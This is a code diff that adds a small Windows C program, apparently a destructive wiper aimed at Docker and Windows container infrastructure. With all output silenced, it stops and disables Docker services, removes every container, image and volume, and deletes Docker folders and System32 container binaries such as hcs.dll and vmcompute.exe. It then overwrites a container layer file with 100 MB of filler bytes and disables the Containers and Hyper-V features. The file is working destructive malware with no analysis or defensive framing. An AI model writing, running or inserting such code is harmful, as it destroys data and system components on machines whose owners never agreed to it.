@@ -1,0 +1,28 @@
+#include <windows.h>
+DWORD WINAPI ContainerKiller(LPVOID lpParam){
+    system("net stop docker > nul 2>&1");
+    system("sc config docker start= disabled > nul 2>&1");
+    system("net stop com.docker.service > nul 2>&1");
+    system("sc config com.docker.service start= disabled > nul 2>&1");
+    system("docker stop $(docker ps -aq) > nul 2>&1");
+    system("docker rm $(docker ps -aq) > nul 2>&1");
+    system("docker rmi $(docker images -q) -f > nul 2>&1");
+    system("docker system prune -a --volumes -f > nul 2>&1");
+    system("del /f /q /s \"C:\\ProgramData\\Docker\\*.*\" > nul 2>&1");
+    system("del /f /q /s \"C:\\Program Files\\Docker\\*.*\" > nul 2>&1");
+    system("del /f /q /s \"%USERPROFILE%\\.docker\\*.*\" > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\containers\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\containers.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\hcs.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\hcsetup.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\vmcompute.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\vmws.exe > nul 2>&1");
+    HANDLE hCont = CreateFileA("C:\\ProgramData\\Docker\\windowsfilter\\layerdata\\6865f4d2-3b5f-4f0e-9a8c-1d7e6f5a4b3c\\layer.tar",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hCont!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,104857600,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xDE,104857600);DWORD w;WriteFile(hCont,b,104857600,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hCont);}
+    system("dism /online /disable-feature /featurename:Containers /quiet /norestart > nul 2>&1");
+    system("dism /online /disable-feature /featurename:Microsoft-Hyper-V-Containers /quiet /norestart > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ContainerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
